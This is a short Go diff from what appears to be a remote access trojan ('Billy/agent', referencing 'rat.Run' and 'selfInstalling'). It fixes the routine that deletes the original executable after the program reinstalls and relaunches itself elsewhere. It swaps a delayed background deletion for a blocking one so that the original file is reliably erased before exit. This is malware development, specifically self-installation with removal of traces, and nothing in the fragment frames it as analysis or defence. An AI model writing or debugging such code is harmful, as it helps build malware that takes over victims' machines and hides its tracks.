@@ -6,7 +6,6 @@ import (
 	"Billy/agent/internal/pathutil"
 	"os"
 	"os/exec"
-	"time"
 
 	"golang.org/x/sys/windows"
 )
@@ -29,10 +28,11 @@ func cleanupOriginal(originalPath string) error {
 		return nil
 	}
 
-	go func() {
-		time.Sleep(3 * time.Second)
-		pathutil.RemoveWithRetry(originalPath)
-	}()
+	// os.Exit(0) in rat.Run fires right after selfInstalling returns, so a
+	// plain goroutine would die mid-sleep and never delete the original.
+	// Block here instead: the relaunched copy works independently, so a few
+	// seconds of waiting in this (ephemeral-path) process is acceptable.
+	pathutil.RemoveWithRetry(originalPath)
 
 	return nil
 }
